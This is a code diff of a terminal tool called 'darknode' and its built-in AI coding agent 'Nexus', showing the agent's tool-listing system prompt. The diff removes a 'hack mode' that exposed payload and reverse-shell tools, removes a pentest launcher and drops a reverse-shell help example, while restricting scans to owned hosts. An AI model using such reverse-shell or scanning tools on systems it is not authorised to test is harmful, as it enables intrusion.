+        if (oMsgs.length === 1) oMsgs[0].content = "Nexus agent (cwd " + cwd + "). One action/step. Tools: read_file{path,offset?,limit?} write_file{path,content} edit_file{path,find,replace} multi_edit{path,edits:[{find,replace}]} apply_patch{patch} list_dir{path?} run_command{command} run_background{command} check_background{id?} stop_background{id} search{pattern,path?} find{glob,path?} http_fetch{url,method?} web_search{query} view_image{path} todo_write{todos} sysinfo{} list_processes{filter?} make_dir{path} move{from,to} copy{from,to} delete{path} repo_map{} find_symbol{name} find_references{name,path?,context?} module_graph{path?} outline{path} verify{kind?} git_tool{op,path?,ref?} lint_format{check?,path?} notebook_edit{path,op,index?,source?} remember{text} discover{query} batch{ops:[{op,path?,pattern?,glob?}]} invariants{} attest{claims?} bisect{test?} explain_break{output?} shrink{test?,paths?} ask_user{question,options:[\"A\",\"B\"]}." + extra + " repo_map{} returns a ranked file+symbol map to get oriented fast; find_symbol{name} jumps to where a function/class is defined; find_references{name} is the reverse — every USAGE/caller of a symbol across the repo, grouped by file with line numbers (def/import/usage tagged), for impact analysis before you rename, change a signature, or delete something. module_graph{path?} is the file-level view: what imports a file and what it imports (its blast radius), or a project summary of the most-imported files + entry points when path is omitted. outline{path} lists one file's functions/classes/types in order with line numbers to get oriented fast. batch{ops} runs several READ-ONLY lookups (op:read/search/glob/list) in ONE call and returns them all together — prefer it over firing many separate read_file/search/find calls when investigating, to save round-trips and tokens. multi_edit makes several edits to one file atomically; apply_patch applies a unified diff or a *** Begin Patch envelope (anchors on context, so line numbers can drift). edit_file/multi_edit tolerate whitespace differences. verify{kind?} auto-detects and runs the project's own tests/build — call it after editing to check your work before you finish. invariants{} lints your pending diff against the repo's declared rules in .nexus/invariants.json (stray debug lines, new TODOs, new dependencies, forbidden-path edits) — call it before finishing so a reviewer-trustable gate catches mistakes tests don't. attest{claims?} reads the tamper-evident audit log and reports exactly what this run touched (files written, commands run, whether the network was used) and can prove declared claims like {\"noNetwork\":true,\"onlyPaths\":[\"src/**\"],\"noDelete\":true}. bisect{test?} binary-searches your per-turn checkpoints, restoring and testing each, to pinpoint the exact turn that broke the tests (then restores the working tree) — use it when a run ends with the tests failing and you don't know which change caused it. explain_break{output?} is the instant version: give it the failing test output and it blames the turn whose changes most likely caused it (no re-running) — a fast first guess before bisect proves it. shrink{test?,paths?} delta-debugs your OWN edits down to the minimal subset of changed files that still breaks the test, reverting the rest to baseline — use it to find the real blast radius when a run touched many files. ask_user{question,options} pauses and asks the user a question — use it ONLY when a real decision is genuinely the user's to make (ambiguous requirement, a destructive/irreversible choice, which of several approaches); never for things you can decide or look up yourself, and never more than needed. Three forms: pick-one ask_user{question,options:[\"A\",\"B\"]} returns {selected,index}; pick-many ask_user{question,options:[...],multi:true} (the user toggles several, Space to check) returns {selected:[...],indices:[...]}; free-text ask_user{question,input:true} (no options; the user types an answer) returns {answer}. git_tool{op} runs READ-ONLY structured git (op: status/log/diff/show/blame/branch) and returns a parsed object — use run_command for commits/pushes. lint_format auto-detects the project formatter and fixes code style in place (prettier/eslint/ruff/black/gofmt); pass check:true to only report. notebook_edit reads and edits Jupyter .ipynb cells structurally (op: read/edit/insert/delete) instead of hand-splicing the JSON. JSON: {\"thought\",\"action\":\"tool\",\"tool\",\"args\"} or {\"thought\",\"action\":\"final\",\"final\"}. Greetings→final." + (tightEdits ? " " + TIGHT_DIR : "") + (minimizeCalls ? " Minimize calls; chain commands." : "") + (lean ? " Terse." : "") + (styleDir(style) ? " " + styleDir(style) : "") + (nexusMd ? "\n" + nexusMd : "");
         if (localReplay.length) { for (const m of localReplay) oMsgs.push(m); localReplay = []; } // restored session → the local model remembers it
         if (imgAttach.length && apiConfigured()) oMsgs.push({ role: "user", content: [{ type: "text", text: promptText }].concat(imgAttach.map((im) => ({ type: "image_url", image_url: { url: "data:" + im.mime + ";base64," + im.b64 } }))) }); // OpenAI-compatible vision
         else if (imgAttach.length) oMsgs.push({ role: "user", content: promptText, images: imgAttach.map((im) => im.b64) }); // Ollama vision (llava / llama3.2-vision / …)
@@ -6152,14 +6104,6 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
         return;
       }
       else if (cmd === "/effort") { const _ml = modelLabel(shownModel() || engine); if (["low", "medium", "high", "xhigh", "max", "ultracode"].includes(arg)) { effort = arg; saveSetting("effort", arg); transcript.push({ role: "system", text: "model " + bold(_ml) + " · effort " + bold(arg) + " — the claude engine uses " + (arg === "low" ? "less thinking (fewer tokens, cheaper; good for mechanical work)" : arg === "ultracode" ? "max thinking and orchestrates multi-agent workflows on every substantive task (fans out, adversarially verifies; by far the most tokens — /budget still caps it)" : arg === "high" || arg === "xhigh" || arg === "max" ? "more thinking (better on hard problems, more tokens)" : "the default thinking budget") + (engineCap(engine, "effort") ? "" : " · note: only claude uses effort; " + engine + " ignores it") }); } else if (arg === "off" || arg === "default") { effort = ""; saveSetting("effort", ""); transcript.push({ role: "system", text: "model " + bold(_ml) + " · effort reset to the model default" }); } else { const _i = EFFORT_LEVELS.findIndex((l) => l[0] === (effort || "high")); pendingEffort = { sel: _i < 0 ? 2 : _i }; render(); } }
-      else if (cmd === "/hack") { hack = arg === "on" ? true : arg === "off" ? false : !hack; transcript.push({ role: "system", text: hack ? red("● HACK MODE") + " — Nexus is now an offensive-security specialist for AUTHORIZED engagements, with the full Darknode toolkit (scan · dns · cert · subs · cve · payloads · revshell · dorks · jwt · hash · totp · encode …) available via run_command. Systems you own or are explicitly in-scope to test only. " + gray("/hack off to exit") : "hack mode OFF — back to the standard coding agent" }); }
-      else if (cmd === "/pentest") {
-        // HYDRA is its own readline program: sharing the TUI's raw-mode stdin left Nexus deaf to
-        // keys once it exited. Hand it the real terminal in a child process, then take it back.
-        const _pt = arg ? arg.trim().split(/\s+/) : [], sub = ["pentest"].concat(_pt.filter((t) => t !== "--authorized").slice(0, 1), _pt.includes("--authorized") ? ["--authorized"] : []); // the default guard needs --authorized for a public target
-        const r = withRealTerminal(() => _cp.spawnSync(process.execPath, process.pkg ? sub : [process.argv[1]].concat(sub), { stdio: "inherit", cwd }));
-        transcript.push({ role: "system", text: r && r.error ? "HYDRA could not start: " + r.error.message : "HYDRA session ended" + (r && r.status ? " (exit " + r.status + ")" : "") + " — a finished engagement leaves its hydra-report-*.md in " + cwd });
-      }
       else if (cmd === "/ai-prompt" || cmd === "/aiprompt") {
         const raw = argstr.trim();
         if (!raw) transcript.push({ role: "system", text: "usage: /ai-prompt <rough prompt> — the AI rewrites & sharpens it, then drops the result in your input box to edit or send" });
@@ -7290,7 +7234,7 @@ function usage() {
 
   ${bold("QUICK START")} ${gray("— new here? try one of these")}
     ${cyan("darknode nexus")}                    ${gray("★ AI coding agent in your terminal (cloud or free local model)")}
-    ${cyan("darknode scan")} <host>              ${gray("fast port scan of a target you're allowed to test")}
+    ${cyan("darknode scan")} <host>              ${gray("fast port scan of this machine or a host you have verified")}
     ${cyan("darknode")}                          ${gray("browse every tool from an interactive menu")}
     ${cyan("darknode docs quickstart")}          ${gray("the full getting-started guide")}
 ${gray("    No AI engine yet? Free & private, runs on your machine:")}
@@ -7310,10 +7254,10 @@ ${renderCommands(COMMAND_GROUPS, { color: cyan, cheats: Object.keys(CHEATS).join
   ${bold("EXAMPLES")}
     ${gray("$")} darknode nexus                            ${gray("# open the AI coder (chat)")}
     ${gray("$")} darknode nexus "add tests to server.js"   ${gray("# one-shot AI task")}
-    ${gray("$")} darknode scan 10.10.14.7 top              ${gray("# port scan")}
-    ${gray("$")} darknode revshell bash 10.10.14.7 4444    ${gray("# reverse-shell one-liner")}
+    ${gray("$")} darknode scan 127.0.0.1 top               ${gray("# port scan this machine")}
+    ${gray("$")} darknode verify example.com               ${gray("# prove you own a domain")}
 
-  ${gray("Use only on systems you are authorized to test.")}
+  ${gray("Active scans (scan, nmap, nuclei, fuzz, subrecon) run only on this machine or targets you prove you own.")}
 `, process.stdout.columns || 80)); // wrapped to the terminal: a long row hard-wrapped mid-word into column 0
 }
 
@@ -7346,5 +7290,5 @@ else if (args.length === 0) {
   else if (process.env.DARKNODE_ENGAGEMENT) { console.error("  " + red("interactive menu is disabled in engagement mode (ungated). Use: darknode <gated command> …")); process.exit(1); }
   else mainMenu();
 }
-else if (args[0] === "-h" || args[0] === "--help") usage();
+else if (args[0] === "-h" || args[0] === "--help" || (args[0] === "help" && args.length === 1)) usage(); // `darknode help` is what the unknown-command hint tells people to run
 else cli(args).then(() => process.exit(process.exitCode || 0)).catch((e) => { console.error("  " + red("error: " + e.message)); process.exit(1); });
